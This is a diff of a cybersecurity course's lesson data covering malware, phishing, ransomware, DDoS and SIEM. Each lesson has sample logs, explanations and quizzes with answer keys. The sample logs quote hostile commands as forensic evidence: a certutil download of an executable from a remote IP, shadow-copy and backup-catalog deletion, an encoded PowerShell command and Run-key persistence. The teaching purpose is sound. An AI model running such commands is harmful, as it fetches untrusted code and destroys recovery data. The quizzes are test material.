-          { q: "Fileless malware evades AV primarily by…", o: ["Encrypting its binary", "Executing in memory via trusted tools like PowerShell, leaving few disk artifacts", "Using UDP", "Deleting registry keys"], a: 1, why: "No file to scan; the payload runs through whitelisted system binaries — behavioral analytics catch what scanners can't." },
-        ],
+
+    {
+      id: "malware", title: "Malware taxonomy", mins: 6,
+      intro: `<p>Classify malware by behavior, not filename: trojans masquerade as useful software, worms self-propagate, ransomware encrypts and extorts, RATs give interactive control, loaders fetch stages. Modern intrusions blend all of it with living-off-the-land binaries to stay quiet.</p>`,
+      artifact: {
+        caption: "Sysmon excerpt, host WS-4412 (UTC)",
+        type: "log",
+        body: `EventID=1  ProcessCreate  2026-12-24T03:11:02Z\nParentImage: C:/Users/rlee/Downloads/invoice_scan.pdf.exe\nImage:       C:/Users/rlee/AppData/Roaming/svchost32.exe\n<span class="cm"># fake system name, user-writable dir, double extension</span>\n\nEventID=3  NetworkConnect  03:11:09Z\nsvchost32.exe -&gt; 185.220.101.44:443   <span class="cm"># periodic beacon</span>\n\n<span class="hl">EventID=13 RegistrySet  03:11:10Z\nTargetObject: HKCU/Software/Microsoft/Windows/CurrentVersion/Run/OneDriveSync\nDetails: C:/Users/rlee/AppData/Roaming/svchost32.exe</span>`,
+        notes: `<p><span class="an">Read</span>The chain reads: user-executed dropper → payload in a user-writable path borrowing a system name → external beacon → <strong>Run-key persistence</strong>. Kill the process without removing the <code>Run</code> value and it returns at next logon.</p>`,
       },
-      {
-        id: "phishing", title: "Phishing & Social Engineering", mins: 7,
-        content: `
-<p>Social engineering hacks <em>humans</em> — the cheapest exploit is trust. Taxonomy:</p>
-<ul>
-<li><strong>Phishing</strong> — mass email. <strong>Spear phishing</strong> — researched, targeted. <strong>Whaling</strong> — executives.</li>
-<li><strong>BEC</strong> (Business Email Compromise) — no malware at all: compromised or lookalike mailbox instructs a fraudulent payment. Billions lost yearly; the highest-value cybercrime by pure text.</li>
-<li><strong>Vishing</strong> — voice (help-desk MFA resets). <strong>Smishing</strong> — SMS. <strong>QR phishing (quishing)</strong> — codes bypass email link scanning.</li>
-<li><strong>MFA fatigue/push bombing</strong>, <strong>tailgating</strong> (walking in behind someone), <strong>pretexting</strong> (invented authority), <strong>baiting</strong> (USB drops), <strong>watering hole</strong> (compromising sites the target group visits).</li>
-</ul>
-<p>Defenses layer: email authentication (<strong>SPF, DKIM, DMARC</strong> — publish DMARC <code>p=reject</code> for your domain), link/button scanning, FIDO2 (phishing-resistant), user training with <em>simulated phishing</em>, payment verification via second channel, and a no-blame reporting culture (the fastest reporter should be celebrated, not scolded).</p>
-<div class="keypoint">DMARC in one line: it tells receivers what to do when mail claiming your domain fails SPF/DKIM alignment — <code>p=none</code> (monitor), <code>p=quarantine</code>, <code>p=reject</code>. Publishing DMARC stops most direct domain spoofing of your email.</div>
-<div class="warstory">Ubisoft, Twilio and Okta all saw 2022-23 breaches start at employee credential phishing with real-time reverse proxies (Evilginx-class) that relay MFA codes live — defeating OTP MFA but not FIDO2 passkeys. The industry's answer is migrating to passkeys.</div>`,
-        recall: "BEC = pure-text fraud, billions. Spear = targeted, whaling = execs, quishing = QR. SPF+DKIM+DMARC(p=reject) stops spoofing. Real-time MFA relay proxies beat OTP; passkeys don't. Report fast, no blame.",
-        quiz: [
-          { q: "A CFO receives a convincing email from 'the CEO' requesting an urgent wire. No malware involved. This is…", o: ["Ransomware", "BEC (business email compromise)", "DDoS", "Cryptojacking"], a: 1, why: "BEC is pure social engineering over email — lookalike/compromised accounts and urgency; consistently the costliest attack class." },
-          { q: "What does DMARC p=reject accomplish?", o: ["Blocks all inbound mail", "Instructs receivers to discard mail failing your domain's SPF/DKIM alignment", "Encrypts email content", "Validates attachments"], a: 1, why: "DMARC is an enforcement policy for your outbound identity — receivers reject unaligned spoofed 'from: you' mail." },
-          { q: "Real-time reverse-proxy phishing kits (Evilginx-class) defeat OTP MFA because…", o: ["They crack the codes", "They proxy the login live, capturing the session cookie after the OTP is entered", "They SIM-swap", "They guess passwords"], a: 1, why: "The victim logs in through the attacker's transparent proxy; the attacker harvests the authenticated session cookie — code included. Origin-bound passkeys break this pattern." },
-        ],
+      diagram: { title: "Typical intrusion chain in five steps", svg: `<svg viewBox="0 0 720 180" xmlns="http://www.w3.org/2000/svg"><rect x="20" y="70" width="115" height="50" fill="none" stroke="hsl(217 32% 30%)"/><text x="77" y="92" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">phish / iso exe</text><text x="77" y="108" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">initial access</text><line x1="135" y1="95" x2="165" y2="95" stroke="hsl(217 32% 30%)"/><polygon points="165,95 155,90 155,100" fill="hsl(217 32% 30%)"/><rect x="165" y="70" width="115" height="50" fill="none" stroke="hsl(217 32% 30%)"/><text x="222" y="92" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">payload in</text><text x="222" y="108" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">%APPDATA%</text><line x1="280" y1="95" x2="310" y2="95" stroke="hsl(217 32% 30%)"/><polygon points="310,95 300,90 300,100" fill="hsl(217 32% 30%)"/><rect x="310" y="70" width="115" height="50" fill="none" stroke="hsl(142 76% 36%)"/><text x="367" y="92" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">Run key</text><text x="367" y="108" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">persistence</text><line x1="425" y1="95" x2="455" y2="95" stroke="hsl(217 32% 30%)"/><polygon points="455,95 445,90 445,100" fill="hsl(217 32% 30%)"/><rect x="455" y="70" width="115" height="50" fill="none" stroke="hsl(217 32% 30%)"/><text x="512" y="92" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">C2 beacon</text><text x="512" y="108" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">:443 egress</text><line x1="570" y1="95" x2="600" y2="95" stroke="hsl(217 32% 30%)"/><polygon points="600,95 590,90 590,100" fill="hsl(217 32% 30%)"/><rect x="600" y="70" width="100" height="50" fill="none" stroke="hsl(217 32% 30%)"/><text x="650" y="92" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">lateral /</text><text x="650" y="108" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">exfil</text></svg>` },
+      recall: `Behavior defines class: trojan = deception, worm = self-spread, RAT = interactive control, loader = stage-2 fetch. Persistence beats process-killing — remove the mechanism, not just the binary.`,
+      quiz: [
+        { q: "Which artifact event is persistence, and what happens if you only terminate the process?", o: ["EventID=3 — the beacon stops and the infection dies with it", "EventID=13 — the Run key respawns svchost32.exe at next logon", "EventID=1 — the parent re-executes on a timer", "None — user-writable payloads cannot persist"], a: 1, why: "The HKCU Run value re-launches the binary every logon; remediation must delete it, not just the process." },
+        { q: "One host is infected; twelve more are within the hour, with no user interaction anywhere. Classification?", o: ["Trojan — the doubling rate indicates successful social engineering", "Worm — propagation without user action is the defining behavior", "RAT — interactive control spreads laterally through shared drives", "Loader — stage-2 downloads spread via network shares"], a: 1, why: "Self-propagation without user action defines the worm class; trojans and RATs need a user or an operator at the wheel." },
+        { q: "Why do attackers run powershell.exe, wmic.exe and certutil.exe instead of custom binaries?", o: ["They bypass the need for initial access entirely", "Signed, trusted binaries blend into normal operations — living-off-the-land avoids dropping detectable files", "They execute at kernel privilege by default", "They are excluded from EDR telemetry licensing"], a: 1, why: "Abusing trusted, signed tools hides among normal admin work; custom binaries are additional artifacts defenders can fingerprint." },
+      ],
+    },
+
+    {
+      id: "phishing", title: "Phishing & social engineering", mins: 6,
+      intro: `<p>Phishing is pretext engineering at scale; spear-phishing adds research; BEC skips links entirely and asks for a wire or W-2s from a trusted-looking executive. Authentication headers — SPF, DKIM, DMARC — tell you whether the sender's infrastructure story holds.</p>`,
+      artifact: {
+        caption: "suspicious message: auth results + headers",
+        type: "log",
+        body: `Authentication-Results: mx.corp.io; spf=fail (domain of\n  corp-billing.com does not designate 203.0.113.77 as permitted sender)\n  <span class="err">dkim=none</span> dmarc=fail (p=none) header.from=corp-billing.com\nFrom: "Corp Payroll" &lt;payroll@corp-billing.com&gt;\nReply-To: <span class="err">payroll.dept@billing-portal.co</span>\nSubject: URGENT - verify W-2 details before 17:00 today\n\nBody: click hxxps://corp-billing.com/verify (resolves to 203.0.113.77,\n  TLS cert issued yesterday to billing-portal.co)`,
+        notes: `<p><span class="an">Read</span>Three independent tells: <strong>SPF fail</strong> (sending IP not authorized), <strong>no DKIM</strong>, and a <strong>Reply-To on a different domain</strong> — the harvest-and-reply pattern. DMARC <code>p=none</code> means failure is logged, not acted on, so the message landed anyway.</p>`,
       },
-      {
-        id: "ransomware", title: "Ransomware & Extortion Economics", mins: 7,
-        content: `
-<p>Modern ransomware is an <strong>industry</strong>: Initial Access Brokers sell footholds, affiliates rent <strong>RaaS</strong> (Ransomware-as-a-Service) kits, negotiators, leak sites and laundering exist. You're not fighting a lone hacker — you're fighting a supply chain.</p>
-<p>Typical kill chain: infostealer/VPN creds → network recon (often via commercial tools like AnyDesk/AD explorer) → escalate to domain admin → <strong>delete backups</strong> → mass encrypt on a weekend/holiday → double extortion (leak site) → sometimes DDoS as tertiary pressure (triple).</p>
-<p>Defense framework (the practical checklist):</p>
-<ul>
-<li><strong>3-2-1-1-0 backups</strong>: 3 copies, 2 media, 1 offsite, 1 <em>immutable/offline</em>, 0 restore-test errors.</li>
-<li><strong>EDR</strong> + block macro/script abuse, disable unused RDP, patch the classics (VPN appliances, Exchange, SMB).</li>
-<li><strong>MFA everywhere</strong>, network segmentation (see Level 2 netsec), least-priv service accounts.</li>
-<li><strong>Tested IR plan</strong>: who pays decisions, legal, cyber insurance, law enforcement, comms.</li>
-</ul>
-<div class="keypoint">Backups only count if they're <strong>immutable or offline and restore-tested</strong>. Gangs' first move is enumerating and deleting backup infrastructure — Veeam/NAS credentials, cloud snapshots. An untested backup is a hope, not a control.</div>
-<div class="warstory">Colonial Pipeline (2021): one leaked VPN password (no MFA), 100GB exfiltrated, pipeline shut for days, regional fuel emergency. The ransom was paid; the recovery cost far exceeded it. One credential, national impact.</div>`,
-        recall: "RaaS = criminal supply chain. Kill chain: creds → recon → domain admin → kill backups → encrypt weekends → leak site. 3-2-1-1-0 immutable tested backups. EDR + MFA + segmentation + tested IR.",
-        quiz: [
-          { q: "Why do modern gangs exfiltrate data before encrypting?", o: ["To sell it for profit", "To pressure payment even if backups make decryption unnecessary", "It speeds encryption", "To report to regulators"], a: 1, why: "Double extortion keeps leverage when victims can restore — publish-or-pay pressure replaces lost encryption leverage." },
-          { q: "In '3-2-1-1-0', the second '1' requires…", o: ["1 encryption pass", "1 immutable or offline backup copy ransomware cannot touch", "1 weekly test", "1 cloud provider"], a: 1, why: "Online backups share the network's fate; immutability (object lock) or air-gapping survives domain-admin compromise." },
-          { q: "The initial access in Colonial Pipeline was…", o: ["Zero-day exploit", "A leaked VPN credential without MFA", "USB drop", "Insider threat"], a: 1, why: "One reused credential on a legacy VPN portal — MFA and credential hygiene would likely have stopped the entire chain." },
-        ],
+      recall: `SPF authorizes sending IPs, DKIM signs content, DMARC aligns and enforces. A lookalike Reply-To and false urgency are social-engineering tells that headers alone never catch.`,
+      quiz: [
+        { q: "Which artifact field most directly explains why the message reached the inbox despite failing authentication?", o: ["spf=fail — the IP is unknown to corp-billing.com", "dmarc=fail (p=none) — the policy requests no action, so failure is logged rather than blocked", "dkim=none — unsigned mail is always delivered", "The Reply-To mismatch, which bypasses MX lookups"], a: 1, why: "With p=none the receiver quarantines or rejects nothing; p=quarantine or p=reject is what turns failure into action." },
+        { q: "A BEC email asks an AP clerk to change a vendor's bank details — no link, no attachment, and it passes SPF/DKIM/DMARC. Which control catches it?", o: ["Stricter DMARC alignment on the executive's domain", "Out-of-band verification of bank-detail changes via a previously known phone number", "URL rewriting and sandbox detonation of all attachments", "Disabling HTML rendering in the mail client"], a: 1, why: "BEC abuses process trust, not infrastructure; authentication passes because the sender is real. Process verification is the countermeasure." },
+        { q: "A user reports entering credentials on a fake page 20 minutes ago. First correct actions?", o: ["Wipe and reimage the laptop before touching the account", "Reset the password, revoke active sessions and tokens, check for MFA changes and forwarding rules", "Block the sender's domain at the mail gateway only", "Wait for authentication logs to confirm compromise before changing anything"], a: 1, why: "Assume harvested creds are in use: rotate, terminate sessions, and check persistence settings like forwarding and MFA re-enrollment." },
+      ],
+    },
+
+    {
+      id: "ransomware", title: "Ransomware & extortion economics", mins: 6,
+      intro: `<p>Modern ransomware is a business: gain access (often bought from an access broker), escalate, steal data, then encrypt and double-extort — pay, or we publish. Defenses that change the economics: tested offline backups, contained blast radius, and closing the initial-access vector.</p>`,
+      artifact: {
+        caption: "fileserver S:/ evidence at discovery",
+        type: "log",
+        body: `S:/finance&gt; dir /b\nHELP_DECRYPT.txt\nFY2026_Q4_forecast.xlsx.<span class="hl">lck</span>\nvendors_master.xlsx.lck\npayroll_december.xlsx.lck\n\n# HELP_DECRYPT.txt (excerpt)\nFiles encrypted with AES-256; key wrapped with RSA-2048.\nPay 0.35 BTC within 72h or data is published on our leak site.\n\n# Windows Security eventlog (same window)\n<span class="err">4688  vssadmin delete shadows /all /quiet</span>\n<span class="err">4688  wbadmin delete catalog -quiet</span>`,
+        notes: `<p><span class="an">Read</span>The <code>.lck</code> renames show encryption finished before discovery; <code>vssadmin delete shadows</code> proves the operator <strong>destroyed local shadow copies</strong> — on-host recovery is gone, leaving only external backups. The leak-site note is a claim to verify, not a fact to trust.</p>`,
       },
-      {
-        id: "ddos", title: "DoS, DDoS & Availability Attacks", mins: 6,
-        content: `
-<p><strong>DoS</strong> = one source exhausts a service. <strong>DDoS</strong> = distributed army (botnets, booter services) — volume measured in Tbps now.</p>
-<p>Vector families:</p>
-<ul>
-<li><strong>Volumetric</strong> — saturate bandwidth: UDP floods, <strong>DNS amplification</strong> (spoofed queries to open resolvers, 50× amplification), NTP/memcached reflection.</li>
-<li><strong>Protocol</strong> — exhaust connection state: <strong>SYN floods</strong>, Ping of Death, smurf.</li>
-<li><strong>Application (L7)</strong> — cheap requests, expensive answers: search floods, login storms, slowloris (hold connections open). Hardest to distinguish from real users.</li>
-</ul>
-<p>Defense: anycast/CDN absorption (Cloudflare/Akamai class), rate limiting, SYN cookies, autoscaling, WAF L7 rules, and — critically — a <strong>runbook and ISP/CDN escalation contacts prepared in advance</strong>. Also know <strong>DoS as a side effect</strong>: the 2022 Microsoft/Azure 'http/2 rapid reset' class (CVE-2023-44487) showed protocol-level L7 floods hitting even hyperscalers.</p>
-<div class="keypoint">Amplification math: a 60-byte spoofed DNS query can trigger a 4000-byte answer to the victim — that 60× multiplier is why open resolvers matter. Run <code>dig +short @yourresolver</code> tests and disable recursion externally.</div>
-<div class="warstory">The 2016 Mirai DDoS on DNS provider Dyn (built from IoT cameras with default passwords) knocked Twitter, Netflix and Reddit offline — an availability attack on infrastructure upstream of the actual victims. Your attack surface includes your providers' attack surface.</div>`,
-        recall: "Volumetric = bandwidth (DNS amplification ~60×). Protocol = state (SYN flood → SYN cookies). L7 = expensive requests (slowloris, search floods). Defend: anycast/CDN, rate limits, runbook ready.",
-        quiz: [
-          { q: "DNS amplification works by…", o: ["Encrypting DNS", "Spoofing the victim's IP in queries to open resolvers that return large answers", "Flooding port 53 directly", "Registering lookalike domains"], a: 1, why: "Small spoofed query, large response to the victim — reflection plus amplification, multiplied by every open resolver on the internet." },
-          { q: "A SYN flood exhausts…", o: ["Disk space", "The target's connection-state table by never completing handshakes", "CPU via hashing", "DNS cache"], a: 1, why: "Half-open connections pile up in memory; SYN cookies let servers allocate state only on completed ACKs." },
-          { q: "Why are L7 application floods hardest to mitigate?", o: ["They use the most bandwidth", "They mimic legitimate user behavior with valid requests", "They only target UDP", "They require botnets"], a: 1, why: "Each request is valid; defense means behavioral/rate analysis per session, not simple packet filtering." },
-        ],
+      recall: `Extortion economics: steal first, encrypt second, leverage both. Shadow-copy deletion is standard tradecraft — only isolated, immutable, tested backups survive the operator.`,
+      quiz: [
+        { q: "What do the two 4688 lines in the artifact tell you about recovery options?", o: ["Backups ran successfully just before encryption began", "Local shadow copies and backup catalogs were deleted — local restore paths are gone", "The attackers encrypted the event log itself", "The AES-256 keys were stored in the deleted catalog"], a: 1, why: "vssadmin/wbadmin deletion is deliberate destruction of recovery state; the remaining options are external backups or negotiation." },
+        { q: "Why do ransomware operators exfiltrate data before encrypting?", o: ["Exfiltration generates the encryption keys", "Double extortion: paying no longer guarantees secrecy, so stolen data is leverage even against restored backups", "Encryption raises packet loss, so bulk data moves first", "Cyber-insurance policies require proof of data theft"], a: 1, why: "Exfiltration-before-encryption converts 'we have backups' from a defense into half a defense — publication pressure remains." },
+        { q: "Which backup design survives an attacker who obtained domain-admin rights?", o: ["Nightly backups on a NAS joined to the same domain with cached domain credentials", "Offline or immutable copies under separate credentials, with scheduled restore tests", "Full backups to the same file server for the fastest restores", "Replication to a second site across the existing domain trust"], a: 1, why: "Domain-admin compromise reaches anything the domain can authenticate to; isolation in credentials and connectivity is what backups need to be restorable." },
+      ],
+    },
+
+    {
+      id: "ddos", title: "DoS, DDoS & availability attacks", mins: 6,
+      intro: `<p>Availability attacks exhaust a resource — bandwidth, connection tables, CPU — from one host (DoS) or many (DDoS). Reflection and amplification rent third parties to multiply traffic. Mitigation is architectural: absorb (anycast, scrubbing), filter (rate limits), and keep state minimal (SYN cookies).</p>`,
+      artifact: {
+        caption: "edge: netflow + conntrack during incident",
+        type: "table",
+        body: `# netflow top talkers, 60s window 09:14-09:15\nsrc                proto  flows    note\n<span class="err">198.51.100.0/24    tcp    41,208   SYN only, handshake never completes</span>\n203.0.113.0/24     udp    38,991   src 1234 -&gt; dst 53 (DNS amplification)\n\n# conntrack table\nSYN_SENT    61,204   <span class="err"># approaching table limit 65,536</span>\nESTABLISHED  3,118\n\n# mitigation state\nSYN cookies: on    anycast /24: advertised    scrubbing RTT: 12ms`,
+        notes: `<p><span class="an">Read</span>The TCP story is a <strong>SYN flood filling the half-open table</strong> — SYN cookies help because they keep no per-connection state. The UDP story is DNS amplification: spoofed sources, small query in, large answer out toward the victim.</p>`,
       },
+      diagram: { title: "Scrubbing before origin", svg: `<svg viewBox="0 0 720 180" xmlns="http://www.w3.org/2000/svg"><rect x="20" y="55" width="170" height="70" fill="none" stroke="hsl(217 32% 30%)"/><text x="105" y="82" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">botnet / amplifiers</text><text x="105" y="100" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">udp 53, 123 reflection</text><line x1="190" y1="90" x2="250" y2="90" stroke="hsl(217 32% 30%)"/><polygon points="250,90 240,85 240,95" fill="hsl(217 32% 30%)"/><rect x="250" y="55" width="170" height="70" fill="none" stroke="hsl(142 76% 36%)"/><text x="335" y="82" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">anycast scrubbing</text><text x="335" y="100" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">filter + rate limit</text><line x1="420" y1="90" x2="480" y2="90" stroke="hsl(217 32% 30%)"/><polygon points="480,90 470,85 470,95" fill="hsl(217 32% 30%)"/><rect x="480" y="55" width="150" height="70" fill="none" stroke="hsl(217 32% 30%)"/><text x="555" y="82" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">origin (VIP /24)</text><text x="555" y="100" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">SYN cookies on</text></svg>` },
+      recall: `Floods exhaust state or bandwidth; amplification multiplies botnet output through third parties. Absorb with anycast and scrubbing, filter with rate limits, and design stateless where possible.`,
+      quiz: [
+        { q: "SYN_SENT sits at 61,204 against a 65,536 limit. What breaks first, and which artifact line shows the countermeasure is already active?", o: ["Router memory; the line 'scrubbing RTT: 12ms'", "The half-open connection table — new legitimate connections are refused; the line 'SYN cookies: on'", "The DNS resolver; the line 'anycast /24: advertised'", "Upstream bandwidth; the line 'ESTABLISHED 3,118'"], a: 1, why: "SYN floods exhaust the state table; SYN cookies answer handshakes statelessly, keeping capacity for legitimate traffic." },
+        { q: "Why is DNS amplification attractive to attackers?", o: ["DNS resolvers always respond over TCP, multiplying the traffic", "Open resolvers reply to a spoofed source with responses many times larger than the query, multiplying botnet output", "DNS traffic bypasses rate limiting by protocol design", "Amplification floods cannot be filtered at network edges"], a: 1, why: "The asymmetry (small query, large response) plus spoofing turns each bot packet into many bytes at the victim; BCP 38 anti-spoofing and response-rate limiting blunt it." },
+        { q: "Your ISP offers to blackhole the attacked /32. What is the trade-off?", o: ["Blackholing filters only the attacking prefixes and leaves legitimate traffic intact", "Blackholing drops ALL traffic to that destination — availability is lost along with the attack", "Blackholing requires SYN cookies enabled at the origin first", "Blackholing only works against UDP floods"], a: 1, why: "A blackhole is a blunt availability trade: the attack stops mattering because nothing gets through. Prefer scrubbing when uptime matters." },
+      ],
+    },
+
     ],
+
     challenge: [
-      { q: "LOLBins (living-off-the-land binaries) complicate detection because…", o: ["They're encrypted", "They are legitimate admin tools abused by attackers, so 'blocked' lists break operations", "They run on mobile", "They avoid networks"], a: 1, why: "certutil/PowerShell/mshta are needed by admins; abuse looks like normal use — detection must model behavior and context." },
-      { q: "An Initial Access Broker sells…", o: ["Malware kits", "Already-established network footholds to ransomware affiliates", "Stolen GPUs", "Phishing templates"], a: 1, why: "IABs monetize entry (VPN creds, web shells); RaaS affiliates buy the foothold and run the extortion — a criminal supply chain." },
-      { q: "Push bombing (MFA fatigue) succeeds by…", o: ["Cracking TOTP seeds", "Spamming approvals until a user accepts one", "SIM-swapping", "Stealing cookies"], a: 1, why: "Human tolerance, not math, is the vulnerability — number-matching and rate limits counter it." },
-      { q: "Slowloris is which DDoS vector class?", o: ["Volumetric", "Protocol/application — holding connections open with partial headers", "DNS amplification", "Reflection"], a: 1, why: "It starves server connection slots with minimal bandwidth — an L7 resource-exhaustion attack." },
-      { q: "Which backup attribute best survives a domain-admin-compromise ransomware event?", o: ["Nightly full to a NAS", "Immutable object-locked copy", "Same-disk second partition", "Cloud sync folder"], a: 1, why: "Immutability/air-gap denies attackers the ability to delete backups even with full admin credentials." },
+      { q: "EDR alerts certutil.exe -urlcache -f http://185.x/psh.exe launched from an archive on a marketing laptop. Classification and next step?", o: ["Worm — quarantine the subnet immediately", "LOLBin-based loader fetch — investigate the parent process and persistence before wiping", "Trojan — restore the host from last night's backup", "False positive — certutil is an administrator tool only"], a: 1, why: "certutil downloading executables is a classic LOLBin loader pattern; chain analysis (parent, persistence, egress) comes before reimaging." },
+      { q: "A wire-transfer request shows clean authentication and asks for urgency. What have the headers proven, and what catches this?", ctx: `spf=pass dkim=pass dmarc=pass header.from=ceo.corp.io\nReply-To: ceo.office.mail@corp-hq-finance.co`, o: ["Authentication proves the CEO sent it — process the wire", "Authentication proves the domain authorized the sender, not the request's legitimacy — verify out-of-band via a known contact", "DMARC p=reject would have blocked this message", "Passing DKIM proves the body was not modified"], a: 1, why: "BEC lives inside legitimate authentication; process controls (out-of-band verification) are the only control aimed at the request itself." },
+      { q: "Ransomware hits at 02:00. Your backup is last night's copy on a domain-joined NAS with cached domain credentials, and the attacker still holds the domain. Restore plan?", o: ["Restore in place after resetting one administrator password", "Isolate: restore to a clean segment, verify backup integrity, rotate all credentials including KRBTGT before rejoining the domain", "Pay the ransom to obtain the decryptor first", "Restore from the NAS directly since it replicated all night"], a: 1, why: "Held domain credentials and a domain-joined backup mean re-encryption is one credential away; isolation plus full credential rotation is the durable order." },
+      { q: "Mirror-port capture shows 40,000 flows per second of 'udp src 198.51.100.7:53 dst 10.0.0.5:41000 len 4092' toward one VIP. Attack and first mitigation?", o: ["SYN flood — enable SYN cookies at the load balancer", "DNS amplification reflection — filter/rate-limit spoofed source-port-53 traffic and engage upstream scrubbing", "Slowloris — raise connection timeouts", "DNS cache poisoning — enable DNSSEC validation"], a: 1, why: "Unsolicited large UDP replies from port 53 are reflection/amplification signatures; anti-spoof filtering and upstream scrubbing act before the VIP does." },
+      { q: "Post-ransomware RCA: initial access was an unpatched VPN CVE, no MFA on the concentrator. Which two actions most reduce recurrence?", o: ["More SIEM dashboards and a weekly security newsletter", "A patch SLA on edge devices plus phishing-resistant MFA on VPN access", "A new EDR contract and an annual penetration test", "Disabling split tunneling and raising account lockout thresholds"], a: 1, why: "Close the actual entry vector (unpatched edge + single factor); dashboards, contracts and lockout tweaks do not touch it." },
     ],
   },
-  /* ---------------- Module 9 ---------------- */
+
+  /* ---------------- secops ---------------- */
   {
-    id: "secops", title: "Security Operations & Incident Response", icon: "📡", tags: "soc siem soar incident response nist playbooks triage logging",
-    blurb: "Life inside the SOC: logs → SIEM → detection → triage → IR lifecycle. The analyst's daily loop.",
+    id: "secops", title: "Security Operations & Incident Response", code: "SOC",
+    skill: "Read a SIEM correlation or alert queue, prioritize by impact and confidence, and run the NIST 800-61 phases and playbook metrics in order.",
+    blurb: "Log pipelines, triage decisions, the IR lifecycle and playbooks that measure themselves.",
+    tags: "siem logging correlation triage soc alerts nist 800-61 incident response containment eradication playbook soar mtta mttr",
     subs: [
-      {
-        id: "siem", title: "Logging & SIEM Fundamentals", mins: 7,
-        content: `
-<p>A <strong>SIEM</strong> (Security Information and Event Management — Splunk, Elastic, Sentinel, Wazuh) aggregates logs from everywhere and makes them queryable and alertable. Pipeline: <strong>collect</strong> (agents, syslog, APIs) → <strong>normalize</strong> (everything to a schema — ECS, OCSF) → <strong>correlate</strong> (rules across sources) → <strong>alert</strong> → <strong>retain</strong> (compliance-driven retention).</p>
-<p>What to log first — the analyst's priority list: authentication (all hosts + VPN + cloud), EDR telemetry, DNS, firewall/proxy, cloud audit trails (AWS CloudTrail, Entra sign-ins), email gateway, and privileged activity. A SIEM starved of auth logs is a firewall dashboard.</p>
-<div class="keypoint">Two disciplines make or break a SIEM: <strong>time sync</strong> (NTP everywhere — timelines fall apart at ±minutes drift) and <strong>normalization</strong> (the same login event named five ways across sources). Correlation is impossible without both.</div>
-<p>Detection content lives as rules: threshold (5 failed logins → alert), correlation (impossible travel: NY login then Singapore 10 min later), behavioral baselines (UEBA). False positive tuning is the permanent job — measure every rule's precision like code quality.</p>
-<div class="warstory">After a compromise, the first forensic question is 'what's our retention?' — 30-day defaults regularly mean the evidence predates the logs. Compliance frameworks (PCI: 12 months) exist because investigators kept arriving too late.</div>`,
-        recall: "SIEM: collect → normalize → correlate → alert → retain. Log auth, EDR, DNS, cloud audit first. NTP + schema = usable timelines. Rules: threshold, correlation, UEBA. Tune precision constantly.",
-        quiz: [
-          { q: "Why does NTP synchronization matter for a SIEM?", o: ["Faster queries", "Accurate cross-source event timelines — correlation breaks with clock drift", "Log compression", "License compliance"], a: 1, why: "Attack chains span many hosts; reconstructing sequence requires consistent timestamps or 'impossible travel' logic produces garbage." },
-          { q: "Which log source usually gives the highest detection value per gigabyte?", o: ["Printer logs", "Authentication logs (hosts, VPN, cloud IdP)", "Weather API logs", "Screensaver events"], a: 1, why: "Nearly every intrusion requires authentication at some stage — auth logs catch credential use, brute force, anomalous sources." },
-          { q: "UEBA-style detections primarily use…", o: ["Signature matching", "Behavioral baselines and anomaly scoring per user/entity", "Port scanning", "Antivirus hashes"], a: 1, why: "User/Entity Behavior Analytics models what's normal per identity and flags deviation — catching novel attacker behavior without signatures." },
-        ],
+
+    {
+      id: "siem", title: "Logging & SIEM fundamentals", mins: 6,
+      intro: `<p>A SIEM centralizes logs, normalizes them to shared fields, correlates events across sources and retains them for investigation. Its value is bounded by coverage and clock sync — an unparsed or unsynchronized source is invisible to detection no matter how loud the console is.</p>`,
+      artifact: {
+        caption: "pipeline overview + correlated event view",
+        type: "log",
+        body: `# pipeline: endpoints -&gt; collector -&gt; SIEM (hot 90d / cold 1y)\n\n# SIEM normalized view (excerpt)\n2026-12-24T03:11:02Z  host=WS-4412  win:4688  proc=powershell.exe\n  cmdline=powershell.exe -enc <span class="hl">SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAI...</span>\n2026-12-24T03:11:04Z  host=WS-4412  win:4624  logon_type=3  user=rlee\n2026-12-24T03:11:09Z  host=WS-4412  fw:allow  dst=185.220.101.44:443\n<span class="cm"># one host, 7 seconds, three sources correlated on normalized fields</span>`,
+        notes: `<p><span class="an">Read</span>Three sources line up on one host inside 7 seconds — process creation, a network logon, an outbound flow to a suspicious IP. That correlation <strong>is</strong> the SIEM's job; no single log tells the story. <code>-enc</code> marks a base64-encoded PowerShell command — decode it, don't ignore it.</p>`,
       },
-      {
-        id: "triage", title: "Detection, Triage & the SOC Model", mins: 7,
-        content: `
-<p>SOC tiers: <strong>Tier 1</strong> triages alerts (true/false positive, initial severity), <strong>Tier 2</strong> investigates (scope, contain), <strong>Tier 3</strong> hunts and engineers detections. <strong>Threat intel</strong> feeds and <strong>CSIRT</strong> handling overlap. Metrics that matter: <strong>MTTD</strong> (mean time to detect) and <strong>MTTR</strong> (mean time to respond) — the industry admits to weeks-months; attackers need hours.</p>
-<p>Triage loop per alert: <strong>validate</strong> (is the data real?), <strong>enrich</strong> (who owns the host? IP reputation? process tree? user context?), <strong>decide</strong> (true positive severity, escalate or close), <strong>document</strong> (every action — the case file is legal evidence).</p>
-<div class="keypoint">The pyramid of pain (David Bianco): blocking a <em>hash</em> pains an attacker for minutes (they recompile); <em>domains/IPs</em> for days; <em>tools</em> for weeks; <strong>TTPs</strong> (behaviors — 'they use scheduled tasks for lateral movement') for months. Build detections on TTPs, not hashes.</div>
